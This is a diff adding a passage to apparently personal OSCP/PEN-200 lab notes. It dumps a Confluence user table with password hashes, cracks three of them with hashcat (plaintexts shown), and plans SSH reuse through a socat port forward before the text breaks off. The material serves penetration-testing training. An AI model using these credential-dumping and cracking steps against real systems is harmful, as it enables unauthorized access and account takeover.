@@ -167,3 +167,102 @@ confluence-#
 `
 
 [Confluence Database documentation](https://confluence.atlassian.com/doc/confluence-data-model-127369837.html)
+
+`confluence=# select * from cwd_user;
+
+id   |   user_name    | lower_user_name | active |      created_date       |      updated_date       | first_name | lower_first_name |   last_name   | lower_last_name |      display_name      |   lower_display_name   |           email_address            |        lower_email_address         |             external_id              | directory_id |                                credential                                 
+--------+----------------+-----------------+--------+-------------------------+-------------------------+------------+------------------+---------------+-----------------+------------------------+------------------------+------------------------------------+------------------------------------+--------------------------------------+--------------+---------------------------------------------------------------------------
+ 229377 | admin          | admin           | T      | 2022-09-09 21:10:26.365 | 2022-09-09 21:10:26.365 | Alice      | alice            | Admin         | admin           | Alice Admin            | alice admin            | alice@industries.internal          | alice@industries.internal          | d9da2333-8bd1-4a8e-82d3-0613aead5d22 |        98305 | {PKCS5S2}3vfgC35A7Gnrxlzbvp32yM8zXvdE8U8bxS9bkP+3aS3rnSJxz4bJ6wqtE8d95ejA
+ 229378 | trouble        | trouble         | T      | 2022-09-09 21:13:04.598 | 2022-09-09 21:13:04.598 |            |                  | Trouble       | trouble         | Trouble                | trouble                | trouble@industries.internal        | trouble@industries.internal        | 84bcf8cf-618d-4bec-b5c0-1b4a21fbcd6b |        98305 | {PKCS5S2}tnbti4h38VDOh0xPrBHr7JBYjev7wws+ETHL1YyjSpIWVUz+66zXwDvbBJkJz342
+ 229379 | happiness      | happiness       | T      | 2022-09-09 21:13:35.831 | 2022-09-09 21:13:35.831 |            |                  | Happiness     | happiness       | Happiness              | happiness              | happiness@industries.internal      | happiness@industries.internal      | 8b9c660a-cfee-48ac-8214-737df1786dd2 |        98305 | {PKCS5S2}1hCLEv054BGYa9QkCAZKSmotKb4d8WbuDc/gGxHngs0cL3+fJ4OmCt6+fUM6HYlc
+ 229380 | hr_admin       | hr_admin        | T      | 2022-09-09 21:13:58.548 | 2022-09-09 21:13:58.548 | HR         | hr               | Admin         | admin           | HR Admin               | hr admin               | hr_admin@industries.internal       | hr_admin@industries.internal       | 0d31acb5-ba51-4725-ae64-ae7f5d51becc |        98305 | {PKCS5S2}aBZZw3HfmgYN3Dzg/Pg7GjagLdo+eRg+0JCCVId/KyNT4oVlNbhWPJtJNazs4F5R
+ 229381 | database_admin | database_admin  | T      | 2022-09-09 21:14:22.459 | 2022-09-09 21:14:22.459 | Database   | database         | Admin Account | admin account   | Database Admin Account | database admin account | database_admin@industries.internal | database_admin@industries.internal | 93d97033-f7d4-4a3c-80f4-55cc5faf03c7 |        98305 | {PKCS5S2}ueMu+nTGBtfeGXGBlXXFcJLdSF4uVHkZxMQ1Bst8wm3uhZcDs56a2ProZiSOk2hv
+ 229382 | rdp_admin      | rdp_admin       | T      | 2022-09-09 21:14:46.153 | 2022-09-09 21:14:46.153 | RDP        | rdp              | Admin         | admin           | RDP Admin              | rdp admin              | rdp_admin@industries.internal      | rdp_admin@industries.internal      | a8f8d9b5-dfcb-480b-b461-8efce939294c |        98305 | {PKCS5S2}vCcYx3LxTYB2KH2Sq4wLNLdAcS+4lX/yTQrvBJngifUEXcnIUHEwW0YnOe86W8tP
+(6 rows)
+
+(END)
+
+
+confluence=# select credential from cwd_user;
+                                credential                                 
+---------------------------------------------------------------------------
+ {PKCS5S2}3vfgC35A7Gnrxlzbvp32yM8zXvdE8U8bxS9bkP+3aS3rnSJxz4bJ6wqtE8d95ejA
+ {PKCS5S2}tnbti4h38VDOh0xPrBHr7JBYjev7wws+ETHL1YyjSpIWVUz+66zXwDvbBJkJz342
+ {PKCS5S2}1hCLEv054BGYa9QkCAZKSmotKb4d8WbuDc/gGxHngs0cL3+fJ4OmCt6+fUM6HYlc
+ {PKCS5S2}aBZZw3HfmgYN3Dzg/Pg7GjagLdo+eRg+0JCCVId/KyNT4oVlNbhWPJtJNazs4F5R
+ {PKCS5S2}ueMu+nTGBtfeGXGBlXXFcJLdSF4uVHkZxMQ1Bst8wm3uhZcDs56a2ProZiSOk2hv
+ {PKCS5S2}vCcYx3LxTYB2KH2Sq4wLNLdAcS+4lX/yTQrvBJngifUEXcnIUHEwW0YnOe86W8tP
+(6 rows)
+`
+
+There are stored hashed user passwords. Try cracking them using John.
+
+The [Hashcat mode number](https://hashcat.net/wiki/doku.php?id=example_hashes) for Atlassian (PBKDF2-HMAC-SHA1) hashes is 12001, so we can pass that to the -m mode flag. After copying the hashes into a file called confluence_hashes.txt, we'll pass this as the first positional argument. We can then pass the fastrack.txt password list that's built into Kali as the final positional argument.
+
+`hashcat -m 12001 confluence_hashes.txt /usr/share/wordlists/fasttrack.txt`
+
+`┌──(jigs㉿kali)-[~/PEN-200]`
+`└─$ hashcat -m 12001 confluence_hashes.txt /usr/share/wordlists/fasttrack.txt`
+`hashcat (v6.2.6) starting`
+
+`OpenCL API (OpenCL 3.0 PoCL 6.0+debian  Linux, None+Asserts, RELOC, LLVM 17.0.6, SLEEF, DISTRO, POCL_DEBUG) - Platform #1 [The pocl project]`
+`============================================================================================================================================`
+`* Device #1: cpu-penryn-Intel(R) Xeon(R) Gold 6154 CPU @ 3.00GHz, 5222/10508 MB (2048 MB allocatable), 2MCU`
+
+`Minimum password length supported by kernel: 0`
+`Maximum password length supported by kernel: 256`
+
+`Hashes: 6 digests; 6 unique digests, 6 unique salts`
+`Bitmaps: 16 bits, 65536 entries, 0x0000ffff mask, 262144 bytes, 5/13 rotates`
+`Rules: 1`
+
+`Optimizers applied:`
+`* Zero-Byte`
+`* Slow-Hash-SIMD-LOOP`
+
+`Watchdog: Temperature abort trigger set to 90c`
+
+`Host memory required for this attack: 0 MB`
+
+`Dictionary cache built:`
+`* Filename..: /usr/share/wordlists/fasttrack.txt`
+`* Passwords.: 262`
+`* Bytes.....: 2430`
+`* Keyspace..: 262`
+`* Runtime...: 0 secs`
+
+`{PKCS5S2}aBZZw3HfmgYN3Dzg/Pg7GjagLdo+eRg+0JCCVId/KyNT4oVlNbhWPJtJNazs4F5R:Welcome1234`
+`{PKCS5S2}vCcYx3LxTYB2KH2Sq4wLNLdAcS+4lX/yTQrvBJngifUEXcnIUHEwW0YnOe86W8tP:P@ssw0rd!`
+`{PKCS5S2}ueMu+nTGBtfeGXGBlXXFcJLdSF4uVHkZxMQ1Bst8wm3uhZcDs56a2ProZiSOk2hv:sqlpass123`
+`Approaching final keyspace - workload adjusted.           `
+
+                                                          
+`Session..........: hashcat`
+`Status...........: Exhausted`
+`Hash.Mode........: 12001 (Atlassian (PBKDF2-HMAC-SHA1))`
+`Hash.Target......: confluence_hashes.txt`
+`Time.Started.....: Sat Mar  1 10:48:56 2025 (1 sec)`
+`Time.Estimated...: Sat Mar  1 10:48:57 2025 (0 secs)`
+`Kernel.Feature...: Pure Kernel`
+`Guess.Base.......: File (/usr/share/wordlists/fasttrack.txt)`
+`Guess.Queue......: 1/1 (100.00%)`
+`Speed.#1.........:     1137 H/s (10.46ms) @ Accel:128 Loops:1024 Thr:1 Vec:4`
+`Recovered........: 3/6 (50.00%) Digests (total), 3/6 (50.00%) Digests (new), 3/6 (50.00%) Salts`
+`Progress.........: 1572/1572 (100.00%)`
+`Rejected.........: 0/1572 (0.00%)`
+`Restore.Point....: 262/262 (100.00%)`
+`Restore.Sub.#1...: Salt:5 Amplifier:0-1 Iteration:9216-9999`
+`Candidate.Engine.: Device Generator`
+`Candidates.#1....: letmein -> starwars`
+`Hardware.Mon.#1..: Util: 81%`
+
+`Started: Sat Mar  1 10:48:11 2025`
+`Stopped: Sat Mar  1 10:48:59 2025`
+
+Password policy appears to not be that strong and were cracked successfully.
+
+Test if these credentials can be used for SSH.
+
+Setup a socat connection for SSH via 2222 and port forward to psql server on port 22:
+
+
